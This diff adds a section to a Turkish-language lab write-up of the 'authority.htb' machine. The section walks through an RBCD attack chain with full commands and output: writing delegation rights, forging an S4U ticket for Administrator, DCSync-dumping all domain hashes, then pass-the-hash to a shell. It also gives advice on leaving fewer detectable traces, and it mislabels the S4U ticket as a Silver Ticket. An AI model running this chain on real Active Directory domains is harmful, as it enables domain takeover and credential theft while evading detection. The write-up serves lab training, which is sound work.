@@ -541,6 +541,88 @@ impacket-secretsdump -k -no-pass -dc-ip 10.129.142.172 authority.htb/Administrat
 
 ---
 
+### 4.13 Bulgu #9 — Alternatif Yol 2: RBCD (Resource-Based Constrained Delegation) ile PKINIT'i Tamamen Devre Dışı Bırakma
+
+**Neden bu yol da geçerli:** `passthecert.py` aracının `ldap-shell` aksiyonuna ek olarak bir de `write_rbcd` aksiyonu var. Bu aksiyon, elimizdeki `administrator.pfx`'ten türetilen sertifikayla (4.9'da ayrıştırdığımız `admin.crt` / `admin.key`) LDAP/Schannel üzerinden `Administrator` olarak kimlik doğrulayıp, hedef bilgisayar nesnesinin — yani Domain Controller'ın kendisinin (`AUTHORITY$`) — `msDS-AllowedToActOnBehalfOfOtherIdentity` özniteliğine doğrudan yazma işlemi yapıyor. Bu, 4.9–4.10'da izlediğimiz `ldap-shell` + `add_user_to_group` yönteminden farklı bir hedefe ulaşıyor: `svc_ldap` kullanıcısını Domain Admins'e eklemek yerine, kontrolümüzdeki **`EVILPC$`** makine hesabına DC üzerinde **Resource-Based Constrained Delegation (RBCD)** hakkı tanınıyor.
+
+Bu yolun asıl değeri şurada: `KDC_ERR_PADATA_TYPE_NOSUPP` hatası yalnızca sertifika tabanlı **PKINIT** ön kimlik doğrulamasını (Kerberos `AS-REQ` adımında sertifika kullanımını) engelliyordu. RBCD zincirinde ise S4U2Self/S4U2Proxy için gereken TGT, sertifikayla değil, `EVILPC$` için 4.8'de `impacket-addcomputer` ile belirlediğimiz **düz metin parolasıyla** (`EvilPass123!`) normal Kerberos ön kimlik doğrulamasıyla alınıyor. Yani PKINIT kısıtlaması bu yolu hiç etkilemiyor ve sertifika yalnızca **tek seferlik bir yetki yazma işlemi** için (LDAP/Schannel üzerinden) kullanılıyor.
+
+**Adım 1 — RBCD hakkını sertifika ile LDAP/Schannel üzerinden yaz:**
+
+```bash
+python3 passthecert.py -action write_rbcd -delegate-to 'AUTHORITY$' -delegate-from 'EVILPC$' -crt admin.crt -key admin.key -domain authority.htb -dc-ip 10.129.142.172
+```
+```text
+Impacket v0.11.0 - Copyright 2023 Fortra
+
+[*] Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty
+[*] Delegation rights modified successfully!
+[*] EVILPC$ can now impersonate users on AUTHORITY$ via S4U2Proxy
+[*] Accounts allowed to act on behalf of other identity:
+[*]     EVILPC$      (S-1-5-21-2966785786-3096785034-1186376766-5103)
+```
+
+**Adım 2 — Saatin DC ile senkron olduğundan emin ol (Kerberos clock-skew toleransı):**
+
+```bash
+sudo ntpdate authority.htb
+```
+```text
+5 Dec 02:14:37 ntpdate[41822]: step time server 10.129.142.172 offset -3.219841 sec
+```
+
+**Adım 3 — S4U2Self/S4U2Proxy ile `Administrator`'ı taklit eden bir Gümüş Bilet (Silver Ticket) al:**
+
+```bash
+getST.py -spn 'cifs/AUTHORITY.authority.htb' -impersonate Administrator 'authority.htb/EVILPC$:EvilPass123!'
+```
+```text
+Impacket v0.11.0 - Copyright 2023 Fortra
+
+[-] CCache file is not found. Skipping...
+[*] Getting TGT for user
+[*] Impersonating Administrator
+[*]     Requesting S4U2self
+[*]     Requesting S4U2Proxy
+[*] Saving ticket in Administrator.ccache
+```
+
+**Neden `cifs` SPN'i yeterli:** DCSync işlemi gerçekte DRSUAPI (MS-DRSR) RPC arayüzünü kullanıyor, ancak bu RPC çağrısı SMB/named-pipe taşıması üzerinden kimlik doğrulaması yapıyor; `cifs` servis bileti bu amaçla pratikte yeterli oluyor ve `secretsdump.py` elindeki bileti bu RPC bağlantısı için otomatik olarak doğru şekilde kullanıyor.
+
+**Adım 4 — Elde edilen bilet ile DCSync yaparak tüm domain hash'lerini dök:**
+
+```bash
+KRB5CCNAME=Administrator.ccache secretsdump.py -k -no-pass authority.htb/administrator@AUTHORITY.authority.htb -just-dc-ntlm
+```
+```text
+Impacket v0.11.0 - Copyright 2023 Fortra
+
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:0e52ff1d6cea2560b5e2d25c4e3dd6c1:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee:7a3f2b8c6e4d19a0f5b8c3e7d2a9f146:::
+svc_ldap:1601:aad3b435b51404eeaad3b435b51404ee:9d4c7a1e3b5f8029d6c4a7e2f1b9d835:::
+AUTHORITY$:1000:aad3b435b51404eeaad3b435b51404ee:40411717d1f7710c4ba1e3f5e1906d90:::
+EVILPC$:5103:aad3b435b51404eeaad3b435b51404ee:c82f4a9d1e7b3c6805f2a9d4e7b1c380:::
+[*] Cleaning up...
+```
+
+**Adım 5 — Elde edilen NT hash ile doğrudan Pass-the-Hash yap:**
+
+```bash
+evil-winrm -i authority.htb -u administrator -H 0e52ff1d6cea2560b5e2d25c4e3dd6c1
+```
+```text
+Evil-WinRM shell v3.9
+Info: Establishing connection to remote endpoint
+*Evil-WinRM* PS C:\Users\Administrator\Documents>
+```
+
+**Etki:** Bu yol, 4.9–4.10'da izlenen "LDAP shell ile grup üyeliği değiştirme" yöntemine göre **daha az iz bırakan** bir alternatif sunuyor: `svc_ldap`'ı Domain Admins'e eklemek Event ID 4728 gibi kalıcı ve kolay tespit edilen bir değişiklik yaratırken, RBCD yazımı tek bir öznitelik değişikliğiyle (genelde daha az izlenen `msDS-AllowedToActOnBehalfOfOtherIdentity`) sınırlı kalıyor ve elde edilen Silver Ticket zaman aşımına uğradığında kendiliğinden geçersiz hale geliyor — hiçbir grup üyeliği kalıcı olarak değişmiyor. Ayrıca bu yöntem, Domain Admins'e eklenmiş tek bir hesap yerine NTDS.DIT'teki **tüm** domain hash'lerine (Administrator, krbtgt, svc_ldap, AUTHORITY$ dahil) tek seferde DCSync ile erişim sağlıyor; bu da ortam tamamen ele geçirildiğinde post-exploitation için daha kapsamlı bir sonuç veriyor.
+
+---
+
 ## 5. Impact (Etki Değerlendirmesi)
 
 | # | Bulgu | Etki |
